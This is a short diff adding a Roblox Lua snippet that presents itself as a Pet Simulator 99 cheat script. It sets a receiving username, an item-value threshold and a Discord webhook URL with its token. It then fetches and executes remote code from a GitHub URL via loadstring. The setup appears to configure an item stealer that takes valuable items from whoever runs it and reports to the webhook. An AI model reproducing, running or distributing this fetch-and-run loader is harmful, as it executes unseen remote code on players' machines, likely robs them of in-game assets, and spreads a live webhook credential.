@@ -1,0 +1,6 @@
+Username = "mostfa121232"
+Username2 = "mostfa121232"
+MinimumRAP = 100000
+Webhook = "https://discord.com/api/webhooks/1528328883714392114/Ypcct76So6bIhhzqKNihtSSTG140UZ7tiZkTXgly5z6HK57y7H9zq4xpFe-TsqWyQSd3"
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/UrbanDEV0/Pet-Simulator-99-Script-OP-/refs/heads/main/roblox",true))()
